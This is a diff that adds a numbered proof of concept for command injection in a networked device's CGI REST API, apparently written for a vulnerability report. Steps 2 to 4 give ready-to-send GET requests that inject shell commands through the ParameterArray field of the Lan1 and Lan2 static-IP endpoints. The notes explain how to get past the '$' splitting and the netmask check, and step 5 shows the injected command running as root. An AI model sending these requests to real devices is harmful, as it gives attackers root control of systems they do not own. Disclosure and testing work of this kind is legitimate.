@@ -1,0 +1,23 @@
+[Step 1] Control: a normal LAN1 configuration. No side effect, shows the intended usage.
+GET /CGI?RestApi=Lan1_SetIpv4StaticIp&ParameterArray=192.168.1.10$255.255.255.0$192.168.1.1 HTTP/1.1
+Host: <target>
+Connection: close
+
+[Step 2] Injection on the connman/ipv4set generation: Parameter[0] ends the command and the trailing "#" comments out the remainder. ParameterArray is split on "$", so the payload itself must not contain that character.
+GET /CGI?RestApi=Lan1_SetIpv4StaticIp&ParameterArray=192.168.1.10;id>/dev/shm/inj.txt;#$255.255.255.0$192.168.1.1 HTTP/1.1
+Host: <target>
+Connection: close
+
+[Step 3] Injection on the NetworkManager generation (same endpoint when /etc/os-release reports VERSION_ID 20.04). Parameter[1] must be a valid dotted netmask or the handler throws before execSync.
+GET /CGI?RestApi=Lan1_SetIpv4StaticIp&ParameterArray=10.1.1.1;id>/dev/shm/n1.txt;#$255.255.255.0$10.1.1.1 HTTP/1.1
+Host: <target>
+Connection: close
+
+[Step 4] Second interface, same defect.
+GET /CGI?RestApi=Lan2_SetIpv4StaticIp&ParameterArray=192.168.2.10;id>/dev/shm/inj2.txt;#$255.255.255.0$192.168.2.1 HTTP/1.1
+Host: <target>
+Connection: close
+
+[Step 5] Read back the proof file produced by the injected command (for example through the console, or through the download route documented separately).
+$ cat /dev/shm/inj.txt
+uid=0(root) gid=0(root) groups=0(root)
